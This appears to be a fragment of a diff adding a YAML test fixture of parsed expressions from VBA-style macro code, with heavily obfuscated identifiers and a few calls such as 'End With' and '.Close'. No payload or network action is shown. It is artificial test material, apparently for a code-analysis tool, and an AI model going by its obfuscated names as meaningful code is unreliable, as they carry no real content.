+                            source: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+                            kind:
+                              type: identifier
+                              name: ³³½½§½½§½½Œ³³½½§½½§½½Œ½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½½½§½½½Ž½½½§½½½²³³½½§½½
+                        - name: null
+                          value:
+                            source: Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½
+                            kind:
+                              type: identifier
+                              name: Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½Œƒ½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½³³½½§½½§½½Œƒ½§½™½½½§½
+                        - name: null
+                          value:
+                            source: '2'
+                            kind:
+                              type: literal
+                              literal: number
+                              value: '2'
+  - line: 17
+    context: call.callee
+    expression:
+      source: End
+      kind:
+        type: identifier
+        name: End
+  - line: 17
+    context: call.arg
+    expression:
+      source: With
+      kind:
+        type: identifier
+        name: With
+  - line: 17
+    context: call.callee
+    expression:
+      source: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½.Close
+      kind:
+        type: member
+        target:
+          source: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+          kind:
+            type: identifier
+            name: Œƒ½§½½½½½§½½Ñ¾½½½½§½½½²³³½½§½½§½½Œƒ½§½™½½½§½™½½½§½½½Ž½½½§½½½²³³½½§½½
+        member: Close
